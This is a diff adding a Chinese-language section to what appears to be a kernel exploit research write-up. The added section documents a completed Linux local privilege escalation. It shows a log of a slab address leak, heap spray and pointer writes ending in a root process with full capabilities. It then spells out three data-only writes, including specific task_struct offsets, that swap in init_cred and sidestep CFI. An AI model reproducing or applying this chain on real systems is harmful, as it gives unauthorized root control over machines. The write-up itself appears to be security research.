@@ -535,6 +535,33 @@ slab 还有 20~30 个空槽，第一次释放既不冻结也不进链，后面�
 `CMP_REQUEUE_PI` 返回 1 而不是 `-EDEADLK`。已改成每次调用一个独立 slot。）
 
 
+---
+
+## 九·八补、**无 `shrink`、无 fake fops、无间接调用的完整提权（`gl-cred-r25.log`）**
+
+```
+[leak] S=0xfffffffe2daf8000 slot=2/35 stride=896 full=0
+[reclaim] tight spray: xattr=256
+[gl] write1 (read mm->owner) rc=0
+[gl] boot_id after write1: c0ce9a37-feff-ffff-b8e7-86248fffffff
+[gl] mm->owner = 0xfffffffe379acec0
+[gl] write2/3 rc=0/0
+[gl] child status: Uid:	0	0	4294967294	0
+[gl] child status: CapEff:	0000007fffffffff
+```
+
+三步指针写全部成功，活子进程的 **euid = 0、CapEff = 0x7fffffffff**：
+
+1. `*(&random_table[5].data) = mm_live + 0x318`，读 `/proc/sys/kernel/random/boot_id`
+   得到活子进程的 `task_struct`（`0xfffffffe379acec0`）；
+2. `*(task + 0x8a0) = init_cred`（`real_cred`）；
+3. `*(task + 0x8a8) = init_cred`（`cred`）。
+
+整条链**只写数据指针**：没有 `fake file_operations`、没有任何间接调用，
+因此与 `CONFIG_CFI_CLANG` 无关；groom 也**没有用 `shrink`**。
+这一步同时验证了要求 (a) 与 (c)。
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
